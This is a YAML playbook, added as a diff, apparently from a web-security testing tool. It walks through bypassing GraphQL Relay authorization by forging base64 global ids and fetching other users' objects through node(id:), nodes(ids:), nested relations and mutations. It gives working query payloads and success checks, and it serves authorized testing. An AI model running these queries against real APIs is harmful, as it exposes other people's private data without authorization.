@@ -1,0 +1,144 @@
+schema_version: "1.1.0"
+id: graphql-relay-node-authz-bypass
+title: "GraphQL Relay node(id:): a second path to objects whose field checks authorization"
+summary: >
+  In Relay-style schemas every object can be fetched by global id through node(id:) (and
+  nodes(ids:)). When authorization is written in a specific field's resolver
+  (document(id:), invoice(id:)) instead of in the type's loader, node(id:) is an unchecked
+  second path to the same object. Global ids are usually base64 of "Type:key", so they can
+  be decoded, edited and re-encoded. Also check other alternate paths: connections and
+  edges, nested relations (owner { documents }), and mutations that return the object.
+category: web-appsec
+tags: [graphql, relay, bola, idor, authz, alternate-path]
+
+target:
+  kind: api
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies to a GraphQL API whose schema exposes the Relay Node interface (a root
+    node(id:) or nodes(ids:) field), whether introspection is open or the field is found
+    by suggestion errors.
+  required_signals:
+    - api.graphql.endpoint.present
+    - api.graphql.relay_node
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: session_token
+    type: token
+    external: true
+  - name: own_id
+    type: string
+    description: A global id of an object you own (from your own queries).
+  - name: victim_id
+    type: string
+    description: A global id of the same type that you may not read.
+
+workflow_start: map-schema
+steps:
+  - id: map-schema
+    intent: >
+      Find node/nodes and the types implementing Node: introspection if open; otherwise
+      probe { node(id:"x") { __typename } } and read "Did you mean" suggestions. List the
+      types with sensitive fields and the specific fields that fetch them by id.
+    impact: read_only
+    consumes: [TARGET_URL, session_token]
+    payloads:
+      - "{ __schema { queryType { name } types { kind name } } }"
+      - "{ node(id: \"x\") { __typename } }   (exists if the error is about the id, not the field)"
+    pivots:
+      on_completion: [decode-global-ids]
+
+  - id: decode-global-ids
+    intent: >
+      Fetch your own objects and decode their ids: base64 of "Type:key" (Relay default),
+      sometimes with a prefix or as JSON. Build victim_id by changing the key (sequential
+      numbers, UUIDs seen elsewhere, ids from shared or public objects) and re-encoding the
+      same way.
+    impact: read_only
+    consumes: [session_token]
+    payloads:
+      - "query { me { documents { id title } } }   then base64-decode each id"
+    captures:
+      - name: own_id
+        from: response.body
+      - name: victim_id
+        from: derived
+    pivots:
+      on_completion: [baseline-control]
+
+  - id: baseline-control
+    intent: >
+      Confirm the specific field refuses the victim object (an authorization error or null
+      for victim_id, data for own_id). Without this refusal it is plain IDOR, not this
+      playbook.
+    impact: read_only
+    consumes: [own_id, victim_id]
+    payloads:
+      - "query ($id: ID!) { document(id: $id) { title } }   with {{victim_id}}   expect: error or null"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "an authorization error (or null) for victim_id, data for own_id"
+        confidence: high
+    pivots:
+      on_success: [alternate-paths]
+      on_failure: [done-negative]
+
+  - id: alternate-paths
+    intent: >
+      Request the same object by every other path, starting with node(id:). Use an inline
+      fragment on the concrete type to read its fields.
+    impact: read_only
+    consumes: [victim_id]
+    payloads:
+      - "query ($id: ID!) { node(id: $id) { __typename id ... on Document { title body } } }"
+      - "query ($ids: [ID!]!) { nodes(ids: $ids) { __typename ... on Document { title body } } }   with [own_id, victim_id]"
+      - "Nested relations: a shared object's owner { documents { ... } } , connections { edges { node { ... } } }"
+      - "Mutation payloads that return the object (e.g. a no-op update by id)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the victim object's fields returned through node/nodes or another path"
+        confidence: high
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Repeat with a second victim object and show the specific field still refuses it, so
+      the difference is the path, not a caching or race artefact.
+    impact: read_only
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "node returns data that document(id:) refuses, reproducibly"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - authorization lives in one field's resolver; node(id:) bypasses it.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the check lives in the type's loader or object policy, so every path
+      enforces it.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/graphql-relay-node-authz-bypass.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "GraphQL Global Object Identification specification (Relay)"
+  - "OWASP API Security Top 10 2023: API1 Broken Object Level Authorization"
+  - "CWE-639, CWE-863"
